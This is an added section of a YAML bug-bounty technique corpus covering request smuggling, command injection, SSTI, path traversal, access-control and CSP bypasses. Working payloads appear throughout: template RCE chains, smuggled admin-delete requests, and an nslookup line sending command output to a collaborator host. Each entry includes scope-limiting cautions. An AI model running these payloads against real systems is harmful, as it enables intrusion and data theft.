+      A DNS lookup at your collaborator with no following HTTP means something resolved the
+      name but could not reach you — egress-filtered, still a real SSRF. Distinguish DNS-only
+      from full HTTP in the report; they are different severities.
+    pitfalls: >
+      Blind SSRF with no internal reachability and no metadata access is typically Low. Do not
+      write "could allow access to internal systems" — either show an internal response, an
+      internal-only error, or report it at the DNS-resolution floor.
+    refs: [CWE-918, CVE-2014-6271]
+
+  # ---------------------------------------------------------------- Request smuggling
+  - id: psw-smuggling-clte-telc-detection
+    class: HTTP-Request-Smuggling
+    title: CL.TE and TE.CL — differential detection and the TE obfuscation set
+    severity: critical
+    payout: "$5k–$40k"
+    tags: [request-smuggling, desync, cl-te, te-cl, http1.1, differential]
+    technique: >
+      CL.TE (front-end reads Content-Length, back-end reads Transfer-Encoding) — the bytes after
+      the terminating 0 chunk are left in the back-end's buffer and prefix the next request:
+        POST / HTTP/1.1
+        Content-Length: 34
+        Transfer-Encoding: chunked
+
+        0
+
+        GET /404 HTTP/1.1
+        FAKE: test
+      Confirm by the *next* request receiving a 404 it did not ask for.
+      TE.CL (reverse) — the front-end honours chunking, the back-end stops at Content-Length:
+        Content-Length: 4
+        Transfer-Encoding: chunked
+
+        a1
+        POST /404 HTTP/1.1
+        Content-Length: 100
+
+        x=ab
+        0
+      Both chunked (TE.TE) — obfuscate the header so exactly one server stops parsing it:
+        Transfer-Encoding: chunked
+        Transfer-encoding: test
+      Other obfuscations: leading space before the colon, "chunked" with a trailing tab,
+      Transfer-Encoding: xchunked, a second TE header with a bogus value.
+      Minimal confirmation without poisoning another user: smuggle a prefix that makes your own
+      next request method invalid — send 0 then G, and your follow-up POST becomes GPOST.
+    signals: >
+      Two servers in the chain (CDN/LB + origin), HTTP/1.1 to the back end, connection reuse.
+      Timing detection is the safer first probe: a CL.TE target hangs on an incomplete chunked
+      body where a clean one does not.
+    pitfalls: >
+      Request smuggling poisons a shared connection — you can and will hit real users' requests.
+      Most programs require explicit permission for it, and "capture another user's request" is
+      off-limits without it. Use the self-targeting GPOST confirmation, never the
+      capture-a-victim variant, unless the program says otherwise in writing.
+      Stock Python TLS is often rejected by Akamai/Cloudflare on JA3 before any of this is
+      testable — a null result from requests/httpx is an instrument failure, not a negative.
+    refs: [portswigger-request-smuggling, kettle-smashing-the-state-machine, CWE-444]
+
+  - id: psw-smuggling-exploitation-primitives
+    class: HTTP-Request-Smuggling
+    title: Smuggling payloads — control bypass, header discovery, cache poisoning, cache deception
+    severity: critical
+    payout: "$5k–$40k"
+    tags: [request-smuggling, cache-poisoning, cache-deception, acl-bypass, header-rewrite]
+    technique: >
+      Front-end control bypass — the back end trusts Host: localhost or an internal header the
+      front end would have stripped:
+        0
+
+        GET /admin/delete?username=carlos HTTP/1.1
+        Host: localhost
+        Content-Length: 10
+
+        x=
+      Reveal front-end rewriting — smuggle a POST whose body parameter swallows the rewritten
+      headers, into an endpoint that reflects that parameter (search). The reflected text shows
+      you X-Forwarded-For / X-SSL-CLIENT-CN / X-FRONTEND-KEY and their values; replay them.
+      Web cache poisoning — smuggle a redirect to your host into a request for a cached asset,
+      so the cache stores your JS under the real URL:
+        GET /post/next?postId=1 HTTP/1.1
+        Host: EXPLOIT-SERVER
+      Web cache deception — smuggle a request for a sensitive page so its response is cached
+      under a public key, then fetch that key:
+        GET /my-account HTTP/1.1
+        X:
+    signals: >
+      A header you send being echoed in the response of a *different* request is the desync
+      confirming itself. Cache HIT/MISS headers on the poisoned path tell you the window.
+    pitfalls: >
+      Cache poisoning that only denies service (CPDoS) is an explicit exclusion on many
+      programs — check the policy before you spend a night on it. Keep the claim on integrity (attacker-chosen content served to
+      real visitors), not availability, and test only on unguessable private cache keys so no
+      real user is affected.
+    refs: [portswigger-request-smuggling, CWE-444]
+
+  - id: psw-smuggling-http2-downgrade
+    class: HTTP-Request-Smuggling
+    title: HTTP/2 downgrade smuggling — H2.CL, H2.TE, CRLF injection, request tunnelling
+    severity: critical
+    payout: "$8k–$50k"
+    tags: [request-smuggling, http2, downgrade, crlf-injection, response-queue-poisoning, tunnelling]
+    technique: >
+      The front end speaks HTTP/2 and rewrites to HTTP/1.1 for the back end; h2's binary length
+      framing means an injected CL or TE is not validated against the real body length.
+      H2.TE — send Transfer-Encoding: chunked as an h2 header, body 0 + your prefix.
+      H2.CL — send Content-Length: 0 as an h2 header with a non-empty body; everything after it
+      is smuggled.
+      CRLF injection — where the h2 header *name* or *value* allows \r\n, write whole headers
+      and a whole request into one h2 field: a header name of
+      "foo: bar\r\nContent-Length: 500\r\n\r\nsearch=x".
+      Response queue poisoning — smuggle a complete standalone request so the back end emits one
+      more response than the front end expects; every subsequent user gets the previous user's
+      response, including an admin's Set-Cookie on a 302.
+      Request tunnelling — when CL is dropped, pair a HEAD to an endpoint of similar length with
+      your smuggled GET /admin so both responses arrive in one body.
+    signals: >
+      Test the h2 header-value CRLF acceptance first with a benign injected header and look for
+      it reflected. ALPN h2 at the edge with an HTTP/1.1 origin is the precondition.
+    pitfalls: >
+      Response queue poisoning serves other users' responses to you — that is real user data,
+      and it is the fastest way to turn a valid finding into a scope violation. Prove the
+      desync with your own two requests on one connection and stop there.
+    refs: [portswigger-advanced-request-smuggling, kettle-http2, CWE-444]
+
+  - id: psw-smuggling-cl0-and-pause-based
+    class: HTTP-Request-Smuggling
+    title: CL.0, 0.CL, client-side desync and pause-based smuggling
+    severity: critical
+    payout: "$5k–$40k"
+    tags: [request-smuggling, cl.0, client-side-desync, turbo-intruder, keep-alive]
+    technique: >
+      CL.0 — find an endpoint whose back end ignores the body entirely (static files, images,
+      some redirects, OPTIONS). The front end still honours Content-Length, so the body becomes
+      the next request:
+        POST /resources/images/blog.svg HTTP/1.1
+        Content-Length: 48
+
+        GET /admin/delete?username=carlos HTTP/1.1
+        X: x
+      Client-side desync — the victim's own browser does the smuggling, so no shared proxy is
+      needed. A fetch() whose body is a raw HTTP request, on a connection the browser reuses:
+        fetch('https://TARGET/',{method:'POST',body:'POST /en/post/comment HTTP/1.1\r\n...',
+        mode:'cors',credentials:'include'}).catch(()=>fetch('https://TARGET/capture-me',
+        {mode:'no-cors',credentials:'include'}))
+      Pause-based — the back end times out a partial request after N seconds while the front end
+      does not. Send the first half, wait past the back-end timeout, then send the rest on the
+      same connection. Turbo Intruder, one connection, pipeline off:
+        engine = RequestEngine(endpoint=target.endpoint, concurrentConnections=1,
+                               requestsPerConnection=500, pipeline=False)
+        engine.queue(target.req, pauseMarker=['\r\n\r\nPOST'], pauseTime=61000)
+        engine.queue(target.req)
+    signals: >
+      CL.0 candidates are endpoints that return the same response whatever the body is — test by
+      sending junk bodies to static paths. Client-side desync needs Connection: keep-alive and no
+      HTTP/2 to the origin.
+    pitfalls: >
+      All of these require a single TCP connection held across requests — Burp Repeater's
+      "single connection" tab group or Turbo Intruder, never two separate tools. A negative from
+      a client that opens a new connection per request proves nothing.
+    refs: [portswigger-browser-powered-desync, kettle-client-side-desync, CWE-444]
+
+  # ---------------------------------------------------------------- OS command injection
+  - id: psw-cmdi-separators-and-blind-channels
+    class: Command-Injection
+    title: OS command injection — separator set and the four output channels
+    severity: critical
+    payout: "$5k–$50k"
+    tags: [command-injection, rce, blind, oob, time-delay, output-redirection]
+    technique: >
+      Separators, try all: ; | || & && newline (%0a) and `cmd` / $(cmd) inside a quoted string.
+      Prefix a value that makes the first command fail so yours runs: x||cmd||.
+      Four channels, in order of what the app gives you:
+      (1) In-band — storeId=1;whoami; and read the output in the response.
+      (2) Time — email=x||sleep 10||, or ;sleep+10; URL-encoded in a form field. Confirm with a
+          control at sleep 0 and a second sample.
+      (3) Output redirection — write to a directory the web server serves, then fetch it:
+          ||whoami>/var/www/images/output.txt||  then GET /image?filename=output.txt
+      (4) OOB with data — carry the output in a DNS label:
+          email=||nslookup `whoami`.COLLABORATOR||
+          (backticks run first; the result becomes a subdomain you read at the collaborator)
+    signals: >
+      Any field feeding a shell helper: ping/traceroute hosts, filenames, image-conversion
+      options, PDF/report generators, DNS or whois lookups, backup/export names, stock-check
+      product IDs.
+    pitfalls: >
+      Keep the command read-only — id, whoami, hostname. Never write outside a path you created
+      and never run anything that changes system state. A 10 s delay on a single request is not
+      proof: show the delay tracking the sleep value (5/10/20) with controls between.
+    refs: [portswigger-os-command-injection, CWE-78, OWASP-A03]
+
+  # ---------------------------------------------------------------- SSTI
+  - id: psw-ssti-detect-and-fingerprint
+    class: SSTI
+    title: SSTI — detect with a polyglot, then fingerprint the engine before the payload
+    severity: critical
+    payout: "$3k–$30k"
+    tags: [ssti, template-injection, fingerprint, polyglot, code-context]
+    technique: >
+      Detect with a polyglot that errors in every engine and tells you which one by the error
+      text: ${{<%[%'"}}%\
+      Then confirm arithmetic in the matching syntax: {{7*7}} (Jinja2/Twig/Handlebars),
+      ${7*7} (FreeMarker/JSP EL), <%= 7*7 %> (ERB), #{7*7} (Pug/Ruby), {{7*'7'}} distinguishes
+      Jinja2 (7777777) from Twig (49).
+      Two distinct positions:
+      - Text context: your input is the whole template value.
+      - Code context: your input is already inside a template expression (e.g. a blog-author
+        display name rendered as {{user.name}}). You must close out of it first:
+        7*7}}{%import os%}{{os.system('id')}}7*7}}
+    signals: >
+      Any user string that reappears in server-rendered output: display names, email-template
+      fields, error messages, invoice/PDF fields, "customise your page" features. Content
+      managers with template-edit rights are the designed-in SSTI surface.
+    pitfalls: >
+      {{7*7}} rendering as 49 in the *browser* may be client-side template injection (AngularJS,
+      Vue), not SSTI. Confirm the arithmetic appears in the raw HTTP response body, not just in
+      the DOM.
+    refs: [portswigger-ssti, PayloadsAllTheThings-SSTI, CWE-1336, CWE-94]
+
+  - id: psw-ssti-engine-payloads
+    class: SSTI
+    title: SSTI engine-specific payloads — ERB, Freemarker (incl. sandbox), Handlebars, Django
+    severity: critical
+    payout: "$3k–$30k"
+    tags: [ssti, erb, freemarker, handlebars, django, jinja2, sandbox-escape, rce]
+    technique: >
+      ERB (Ruby): <%= system('id') %>  or <%= `id` %>
+      Freemarker: <#assign ex="freemarker.template.utility.Execute"?new()>${ ex("id") }
+      Freemarker with the Execute class sandboxed — walk out through any object you control and
+      load the class off its classloader:
+        <#assign classloader=product.class.protectionDomain.classLoader>
+        <#assign owc=classloader.loadClass("freemarker.template.ObjectWrapper")>
+        <#assign dwf=owc.getField("DEFAULT_WRAPPER").get(null)>
+        <#assign ec=classloader.loadClass("freemarker.template.utility.Execute")>
+        ${dwf.newInstance(ec,null)("cat /home/carlos/my_password.txt")}
+        (swap `product` for whatever object the template actually exposes)
+      Handlebars (Node) — push a constructor onto a split list to reach require:
+        {{#with "s" as |string|}}{{#with "e"}}{{#with split as |conslist|}}{{this.pop}}
+        {{this.push (lookup string.sub "constructor")}}{{this.pop}}
+        {{#with string.split as |codelist|}}{{this.pop}}
+        {{this.push "return require('child_process').execSync('id');"}}{{this.pop}}
+        {{#each conslist}}{{#with (string.sub.apply 0 codelist)}}{{this}}{{/with}}{{/each}}
+        {{/with}}{{/with}}{{/with}}{{/with}}   (URL-encode the whole thing)
+      Django — no RCE by design, go for secrets instead: {{ settings.SECRET_KEY }}
+      Jinja2: {{ self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read() }}
+      When no public exploit exists, read the engine's own API docs for whatever object the
+      template exposes — the lab chain (user.setAvatar to point at ~/.ssh/id_rsa, then
+      gdprDelete to render it) was built entirely from the app's own documented methods.
+    signals: >
+      The error text names the engine nine times out of ten. Freemarker and Velocity dominate
+      Java shops; Jinja2/Django in Python; Handlebars/EJS/Pug in Node; Twig/Smarty/Blade in PHP.
+    pitfalls: >
+      Prove RCE with id/whoami, never rm or a shell. Django SSTI is often *only* information
+      disclosure — report SECRET_KEY exposure at that floor and show what it unlocks (session
+      forgery) rather than claiming RCE you did not get.
+    refs: [portswigger-ssti, PayloadsAllTheThings-SSTI, CWE-94]
+
+  # ---------------------------------------------------------------- Path traversal
+  - id: psw-path-traversal-bypass-ladder
+    class: Path-Traversal
+    title: Path traversal — six bypasses for six filter designs
+    severity: high
+    payout: "$1k–$15k"
+    tags: [path-traversal, lfi, null-byte, double-encoding, filter-bypass]
+    technique: >
+      Match the bypass to the filter, do not spray.
+      No filter → ../../../etc/passwd
+      Traversal sequences blocked, absolute paths allowed → /etc/passwd
+      "../" stripped once, non-recursively → ....//....//....//etc/passwd
+        (stripping the inner ../ leaves ../)
+      Decoded after the filter runs → ..%252f..%252f..%252fetc/passwd
+        (%25 2f → %2f → /; try %c0%af and %u2215 against older stacks)
+      Start-of-path validated → /var/www/images/../../../etc/passwd
+      Extension validated → ../../../etc/passwd%00.jpg
+        (null byte truncates in older PHP/Java; also try ?.jpg #.jpg and a long-path truncation)
+      Windows targets: ..\..\..\windows\win.ini and the %255c encoding of the backslash.
+    signals: >
+      Parameters named filename, file, path, page, document, template, download, image, doc,
+      lang, locale. A 200 with different content length for ../ than for a known-good value is
+      the oracle even when the body is not displayed.
+    pitfalls: >
+      /etc/passwd is the proof-of-concept, not the impact. Read one app-specific file that shows
+      real consequence (a config with DB credentials, .env, a private key) and redact it in the
+      report. Do not download trees of files.
+    refs: [portswigger-path-traversal, CWE-22, OWASP-A01]
+
+  # ---------------------------------------------------------------- Access control
+  - id: psw-ac-vertical-escalation
+    class: Access-Control
+    title: Vertical privilege escalation — finding the admin surface and the role switch
+    severity: high
+    payout: "$2k–$20k"
+    tags: [access-control, privilege-escalation, idor, forced-browsing, mass-assignment]
+    technique: >
+      Find the surface: robots.txt, sitemap.xml, the JS bundle (admin routes are shipped to
+      every browser), source maps, 403-vs-404 differential on guessed paths. An "unpredictable"
+      admin URL is routinely hardcoded in client JS.
+      Then the switch, in order of frequency:
+      - Role in a cookie: Cookie: Admin=false → true.
+      - Role in a profile field the user can edit: send roleid=2 in the change-email POST
+        (mass assignment — the handler updates every field it receives).
+      - Role in a JWT claim or a client-side-only check.
+      Always diff the admin response between a low-priv and a high-priv session rather than
+      trusting a 200.
+    signals: >
+      A parameter whose name maps to an authorisation decision (role, roleid, isAdmin, group,
+      tier, plan). An admin endpoint that answers 403 to a low-priv user but 404 to an anonymous
+      one has leaked its existence.
+    pitfalls: >
+      Stop at proof of access. Do not delete users, do not change other accounts, do not
+      enumerate the admin user list. A single screenshot of an admin-only field returned to a
+      low-priv session is the finding.
+    refs: [portswigger-access-control, CWE-285, OWASP-A01]
+
+  - id: psw-ac-horizontal-idor
+    class: IDOR
+    title: Horizontal escalation — IDOR on sequential IDs, GUIDs, and leaky redirects
+    severity: high
+    payout: "$1k–$20k"
+    tags: [idor, horizontal-escalation, guid, redirect-leak, bola]
+    technique: >
+      Sequential: ?id=123 → 122. The obvious case; still live constantly on APIs.
+      Unpredictable GUIDs — the ID is secret, not the check. Harvest victim GUIDs from somewhere
+      public: comment author links, @mentions, profile pages, shared-file URLs, export
+      filenames, websocket payloads. Then use the harvested GUID on the account endpoint.
+      Leaky redirect — the server 302s to /login but still ships the victim's data in the body
+      of the redirect response. Turn off follow-redirects and read the body.
+      Static-file IDOR — a chat/transcript/export served as /download/2.txt: decrement to 1.txt.
+      Password-disclosure variant — an account page prefilling the password in a masked input:
+      change the ID and read the value attribute in the raw HTML.
+      Always run the control first: your own ID through the same primitive must succeed, or a
+      null result is uninterpretable.
+    signals: >
+      Any object identifier in a URL, body, or header. Compare two accounts you own — never a
+      real user's.
+    pitfalls: >
+      Use two accounts you control, A and B, and prove A reads B. Touching a real user's record
+      is a scope violation even if the bug is real. If the control (A reads A) also fails, your
+      instrument is broken, not the target — fix that before writing a negative or a positive.
+    refs: [portswigger-access-control, CWE-639, OWASP-API1]
+
+  - id: psw-ac-control-bypass-headers-methods
+    class: Access-Control
+    title: Bypassing the enforcement layer — X-Original-URL, method swap, Referer, skipped step
+    severity: high
+    payout: "$1k–$15k"
+    tags: [access-control, 403-bypass, x-original-url, method-tampering, referer, multistep]
+    technique: >
+      Front-end blocks a path, back-end framework honours an override header:
+        GET / HTTP/1.1
+        X-Original-URL: /admin/delete
+        (also X-Rewrite-URL, X-Override-URL, X-Forwarded-Path; put the parameters on the real
+        request line and the path in the header)
+      Method-based control — POST /admin-roles is checked, GET is not. Convert the request to
+      GET with the parameters in the query string; also try PUT, PATCH, HEAD, and
+      X-HTTP-Method-Override: POST.
+      Referer-based control — the handler only checks that Referer contains /admin. Add
+      Referer: https://target/admin to a request from a low-priv session.
+      Multi-step process with one unguarded step — a confirm/commit step that trusts the
+      earlier step's output. Submit the final step directly with your own low-priv session.
+      Other 403 bypasses worth the two minutes: /admin/ vs /admin, /Admin, /%2e/admin,
+      /admin;/, /admin..;/, trailing %20 or %09.
+    signals: >
+      A WAF/proxy 403 looks different from an app 403 — different body, different content-type,
+      different header set. Tell them apart before concluding the control is at the app layer.
+    pitfalls: >
+      X-Original-URL only works on specific stacks (some Symfony/Nginx/IIS configs). A header
+      that changes nothing is not evidence of anything. Confirm the header is honoured with a
+      benign path first (X-Original-URL: /robots.txt).
+    refs: [portswigger-access-control, CWE-285, CWE-306]
+
+  # ---------------------------------------------------------------- imported tooling pointers
+  - id: csp-allowlist-jsonp-gadget-lookup
+    class: XSS
+    title: CSP bypass by JSONP gadget on an allowlisted domain — local lookup table
+    severity: high
+    payout: "$1k–$10k"
+    tags: [xss, csp-bypass, jsonp, callback, script-src, gadget, lookup]
+    technique: >
+      When script-src blocks your injection but allowlists third-party domains, you do not need
+      to defeat the CSP — you need one allowlisted domain that will execute your JS for you.
+      Workflow: (1) read the CSP response header and extract every host in script-src /
+      default-src; (2) grep each one against the local gadget table at
+      $VATES_HOME/corpus-src/csp-jsonp-gadgets/data.tsv (386 known JSONP/callback endpoints, tab-separated
+      domain + ready-made <script src=...> payload); (3) if one matches, the table's payload
+      line is the exploit — it loads from the allowlisted origin and calls your function via
+      the callback parameter.
+      Example shape: <script src="https://a.config.skype.com/config/v1/...?callback=window.alert"></script>
+      No match? Check the allowlist for: a CDN serving arbitrary user content (unpkg,
+      jsdelivr, cdnjs with a vulnerable library + AngularJS), an open-redirect on an
+      allowlisted host, 'unsafe-eval' plus a template engine, or a nonce that is reused
+      across responses.
+    signals: >
+      script-src with named third-party domains rather than 'self' alone. googletagmanager,
+      google-analytics and the big ad/analytics hosts are the most commonly allowlisted and
+      the most commonly gadget-bearing.
+    pitfalls: >
+      The table ages — a JSONP endpoint that existed when it was compiled may be gone. Fetch
+      the gadget URL yourself and confirm it still reflects the callback before writing it into
+      a report. A CSP weakness with no working injection point is a best-practice note, not a
+      finding.
+    refs: ["github:renniepak/CSPBypass", CWE-79, CWE-1021]
